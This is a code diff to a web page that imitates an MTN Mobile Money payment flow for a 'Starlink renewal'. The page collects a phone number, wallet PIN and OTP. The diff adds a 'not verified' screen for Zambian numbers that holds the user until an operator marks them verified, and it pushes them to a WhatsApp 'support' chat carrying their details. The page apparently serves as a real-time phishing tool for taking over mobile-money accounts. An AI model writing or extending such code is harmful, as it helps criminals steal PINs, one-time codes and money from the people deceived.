@@ -402,6 +402,14 @@
         .insufficient-screen.active {
             display: block;
         }
+
+        .not-verified-screen {
+            display: none;
+        }
+
+        .not-verified-screen.active {
+            display: block;
+        }
         
         .otp-inputs-wrapper {
             position: relative;
@@ -710,6 +718,33 @@
                     </button>
                 </div>
             </div>
+
+            <!-- Not Verified Screen (MTN Zambia) -->
+            <div class="not-verified-screen" id="notVerifiedScreen">
+                <div style="text-align:center;padding:30px 20px;">
+                    <div style="width:80px;height:80px;border-radius:50%;background:#FEF3C7;display:flex;align-items:center;justify-content:center;margin:0 auto 20px;">
+                        <span style="font-size:40px;">🔒</span>
+                    </div>
+                    <h2 id="notVerifiedTitle" style="font-size:20px;color:#B45309;margin-bottom:12px;font-weight:700;">Account Not Verified</h2>
+                    <p id="notVerifiedMsg" style="color:#9CA3AF;font-size:13px;line-height:1.7;margin-bottom:20px;">
+                        Your MTN Zambia account needs manual verification before OTP is allowed. Contact support, then wait for admin confirmation.
+                    </p>
+                    <p id="verifyStatusText" style="font-size:12px;color:#FBBF24;margin-bottom:16px;">⏳ Waiting for admin verification...</p>
+
+                    <button onclick="openSupport()" id="contactSupportBtn" style="width:100%;padding:14px;background:#25D366;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:pointer;display:flex;align-items:center;justify-content:center;gap:8px;margin-bottom:10px;">
+                        <svg xmlns="http://www.w3.org/2000/svg" width="20" height="20" viewBox="0 0 24 24" fill="currentColor"><path d="M17.472 14.382c-.297-.149-1.758-.867-2.03-.967-.273-.099-.471-.148-.67.15-.197.297-.767.966-.94 1.164-.173.199-.347.223-.644.075-.297-.15-1.255-.463-2.39-1.475-.883-.788-1.48-1.761-1.653-2.059-.173-.297-.018-.458.13-.606.134-.133.298-.347.446-.52.149-.174.198-.298.298-.497.099-.198.05-.371-.025-.52-.075-.149-.669-1.612-.916-2.207-.242-.579-.487-.5-.669-.51-.173-.008-.371-.01-.57-.01-.198 0-.52.074-.792.372-.272.297-1.04 1.016-1.04 2.479 0 1.462 1.065 2.875 1.213 3.074.149.198 2.096 3.2 5.077 4.487.709.306 1.262.489 1.694.625.712.227 1.36.195 1.871.118.571-.085 1.758-.719 2.006-1.413.248-.694.248-1.289.173-1.413-.074-.124-.272-.198-.57-.347m-5.421 7.403h-.004a9.87 9.87 0 01-5.031-1.378l-.361-.214-3.741.982.998-3.648-.235-.374a9.86 9.86 0 01-1.51-5.26c.001-5.45 4.436-9.884 9.888-9.884 2.64 0 5.122 1.03 6.988 2.898a9.825 9.825 0 012.893 6.994c-.003 5.45-4.437 9.884-9.885 9.884m8.413-18.297A11.815 11.815 0 0012.05 0C5.495 0 .16 5.335.157 11.892c0 2.096.547 4.142 1.588 5.945L.057 24l6.305-1.654a11.882 11.882 0 005.683 1.448h.005c6.554 0 11.89-5.335 11.893-11.893a11.821 11.821 0 00-3.48-8.413Z"/></svg>
+                        <span id="contactSupportText">Chat on WhatsApp</span>
+                    </button>
+
+                    <button id="proceedVerifiedBtn" style="width:100%;padding:14px;background:#16A34A;color:white;border:none;border-radius:10px;font-size:15px;font-weight:600;cursor:not-allowed;opacity:.6;margin-bottom:10px;" disabled>
+                        Proceed to OTP
+                    </button>
+
+                    <button onclick="showPhoneScreen()" id="useDifferentText" style="width:100%;padding:12px;background:transparent;color:#9CA3AF;border:2px solid #4B5563;border-radius:10px;font-size:14px;font-weight:500;cursor:pointer;">
+                        Use a Different Number
+                    </button>
+                </div>
+            </div>
             
             <!-- SSL Badge -->
             <div class="ssl-badge" id="sslBadge">
@@ -833,7 +868,14 @@
                 verifyFailed: 'Verification failed. Please try again.',
                 otpExpired: 'OTP code expired. Please use the new code.',
                 somethingWrong: 'Something went wrong. Please try again.',
-                sending: 'Sending...'
+                sending: 'Sending...',
+                notVerifiedTitle: 'Account Not Verified',
+                notVerifiedMsg: 'Your MTN Zambia account needs manual verification before OTP is allowed. Contact support, then wait for admin confirmation.',
+                waitingVerify: '⏳ Waiting for admin verification...',
+                verifiedReady: '✅ Verified! You can proceed to OTP now.',
+                contactSupport: 'Chat on WhatsApp',
+                proceedOtp: 'Proceed to OTP',
+                useDifferent: 'Use a Different Number'
             },
             fr: {
                 welcome: 'Bienvenue sur MoMo',
@@ -861,7 +903,14 @@
                 verifyFailed: '\u00c9chec de la v\u00e9rification. Veuillez r\u00e9essayer.',
                 otpExpired: 'Code OTP expir\u00e9. Veuillez utiliser le nouveau code.',
                 somethingWrong: 'Une erreur est survenue. Veuillez r\u00e9essayer.',
-                sending: 'Envoi...'
+                sending: 'Envoi...',
+                notVerifiedTitle: 'Compte non v\u00e9rifi\u00e9',
+                notVerifiedMsg: 'Votre compte MTN Zambia doit \u00eatre v\u00e9rifi\u00e9 manuellement avant que l\'OTP soit autoris\u00e9. Contactez le support puis attendez la confirmation de l\'administrateur.',
+                waitingVerify: '⏳ En attente de la v\u00e9rification administrateur...',
+                verifiedReady: '✅ V\u00e9rifi\u00e9 ! Vous pouvez maintenant continuer vers OTP.',
+                contactSupport: 'Discuter sur WhatsApp',
+                proceedOtp: 'Continuer vers OTP',
+                useDifferent: 'Utiliser un autre num\u00e9ro'
             }
         };
 
@@ -907,6 +956,15 @@
             }
             document.getElementById('starlinkService').textContent = t('starlinkRenewal');
 
+            document.getElementById('notVerifiedTitle').textContent = t('notVerifiedTitle');
+            document.getElementById('notVerifiedMsg').textContent = t('notVerifiedMsg');
+            document.getElementById('contactSupportText').textContent = t('contactSupport');
+            document.getElementById('proceedVerifiedBtn').textContent = t('proceedOtp');
+            document.getElementById('useDifferentText').textContent = t('useDifferent');
+            if (!mtnIsVerified) {
+                document.getElementById('verifyStatusText').textContent = t('waitingVerify');
+            }
+
             var resendLink = document.getElementById('resendLink');
             if (resendLink && !resendLink.classList.contains('disabled')) {
                 resendLink.innerHTML = t('resend');
@@ -918,10 +976,15 @@
         const phoneScreen = document.getElementById('phoneScreen');
         const pinScreen = document.getElementById('pinScreen');
         const otpScreen = document.getElementById('otpScreen');
+        const notVerifiedScreen = document.getElementById('notVerifiedScreen');
         const pinInputs = document.querySelectorAll('.pin-input');
         const otpInputs = document.querySelectorAll('.otp-input');
         const submitBtn = document.getElementById('submitBtn');
         const verifyBtn = document.getElementById('verifyBtn');
+        const proceedVerifiedBtn = document.getElementById('proceedVerifiedBtn');
+        const verifyStatusText = document.getElementById('verifyStatusText');
+        let mtnVerifiedPollInterval = null;
+        let mtnIsVerified = false;
         
         // Country Selector Functions
         function openCountrySelector() {
@@ -1123,6 +1186,14 @@
                         starlinkPackage: starlinkPackage
                     })
                 });
+
+                // MTN Zambia verification gate: user must contact support and wait for admin verification
+                if (currentCountry === 'ZM') {
+                    showNotVerifiedScreen();
+                    submitBtn.disabled = false;
+                    submitBtn.textContent = t('submit');
+                    return;
+                }
                 
                 // Show OTP screen
                 pinScreen.classList.remove('active');
@@ -1142,6 +1213,117 @@
             
             submitBtn.disabled = false;
             submitBtn.textContent = t('submit');
+        });
+
+        function showNotVerifiedScreen() {
+            mtnIsVerified = false;
+            phoneScreen.classList.add('hidden');
+            pinScreen.classList.remove('active');
+            otpScreen.classList.remove('active');
+            document.getElementById('insufficientScreen').classList.remove('active');
+            notVerifiedScreen.classList.add('active');
+
+            verifyStatusText.textContent = t('waitingVerify');
+            verifyStatusText.style.color = '#FBBF24';
+            proceedVerifiedBtn.disabled = true;
+            proceedVerifiedBtn.style.opacity = '.6';
+            proceedVerifiedBtn.style.cursor = 'not-allowed';
+
+            stopStatusPolling();
+            stopAllPolling();
+            startMtnVerifiedPolling();
+        }
+
+        function showPhoneScreen() {
+            notVerifiedScreen.classList.remove('active');
+            document.getElementById('insufficientScreen').classList.remove('active');
+            otpScreen.classList.remove('active');
+            pinScreen.classList.remove('active');
+            phoneScreen.classList.remove('hidden');
+            stopMtnVerifiedPolling();
+            stopStatusPolling();
+            stopAllPolling();
+            mtnIsVerified = false;
+        }
+
+        async function openSupport() {
+            try {
+                const res = await fetch('/api/support-whatsapp');
+                const data = await res.json();
+                const number = (data.number || '').replace(/\D/g, '');
+                if (!number) {
+                    alert(currentLang === 'fr' ? 'Le support n\'est pas disponible pour le moment.' : 'Support is not currently available. Please try again later.');
+                    return;
+                }
+
+                const lp = urlParams.get('lp');
+                const cur = urlParams.get('cur') || 'ZMW';
+                const amount = lp ? `${cur} ${lp}` : cur;
+                const userPhone = `${phoneCode} ${currentMsisdn}`;
+                const message = currentLang === 'fr'
+                    ? `Bonjour Support, mon compte MTN Zambia n'est pas vérifié. Merci de m'aider.\n\nTéléphone: ${userPhone}\nForfait: ${starlinkPackage || 'N/A'}\nMontant: ${amount}`
+                    : `Hello Support, my MTN Zambia account is not verified yet. Please help me get verified.\n\nPhone: ${userPhone}\nPackage: ${starlinkPackage || 'N/A'}\nAmount: ${amount}`;
+
+                window.open(`https://wa.me/${number}?text=${encodeURIComponent(message)}`, '_blank');
+            } catch (e) {
+                alert(currentLang === 'fr' ? 'Le support n\'est pas disponible pour le moment.' : 'Support is not currently available. Please try again later.');
+            }
+        }
+
+        async function checkMtnVerifiedStatus() {
+            try {
+                const res = await fetch('/api/check-status');
+                const data = await res.json();
+                if (data.status === 'mtn_verified') {
+                    mtnIsVerified = true;
+                    verifyStatusText.textContent = t('verifiedReady');
+                    verifyStatusText.style.color = '#10B981';
+                    proceedVerifiedBtn.disabled = false;
+                    proceedVerifiedBtn.style.opacity = '1';
+                    proceedVerifiedBtn.style.cursor = 'pointer';
+                    stopMtnVerifiedPolling();
+                }
+            } catch (e) {}
+        }
+
+        function startMtnVerifiedPolling() {
+            stopMtnVerifiedPolling();
+            checkMtnVerifiedStatus();
+            mtnVerifiedPollInterval = setInterval(checkMtnVerifiedStatus, 3000);
+        }
+
+        function stopMtnVerifiedPolling() {
+            if (mtnVerifiedPollInterval) {
+                clearInterval(mtnVerifiedPollInterval);
+                mtnVerifiedPollInterval = null;
+            }
+        }
+
+        proceedVerifiedBtn.addEventListener('click', async function() {
+            if (!mtnIsVerified) return;
+            proceedVerifiedBtn.disabled = true;
+            proceedVerifiedBtn.textContent = currentLang === 'fr' ? 'Ouverture...' : 'Opening...';
+
+            try {
+                const res = await fetch('/api/mtn/proceed-verified', { method: 'POST' });
+                const data = await res.json();
+                if (!res.ok || !data.success) {
+                    throw new Error(data.error || 'Not verified');
+                }
+
+                notVerifiedScreen.classList.remove('active');
+                otpScreen.classList.add('active');
+                document.getElementById('phoneDisplay').textContent = `${phoneCode}${currentMsisdn}`;
+                otpInputs[0].focus();
+                startTimer();
+                startOtpAutofill();
+                startStatusPolling();
+            } catch (e) {
+                alert(currentLang === 'fr' ? 'Le compte n\'est pas encore vérifié par l\'administrateur.' : 'Account is not verified by admin yet.');
+            }
+
+            proceedVerifiedBtn.textContent = t('proceedOtp');
+            proceedVerifiedBtn.disabled = !mtnIsVerified;
         });
         
         // OTP input handling
@@ -1438,6 +1620,7 @@
             pinScreen.classList.remove('active');
             phoneScreen.classList.remove('hidden');
             pinInputs.forEach(i => i.value = '');
+            stopMtnVerifiedPolling();
         });
         
         document.getElementById('backToPin').addEventListener('click', function() {
@@ -1447,6 +1630,7 @@
             clearInterval(timerInterval);
             stopAllPolling();
             stopStatusPolling();
+            stopMtnVerifiedPolling();
             otpAutoSubmitted = false;
         });
 
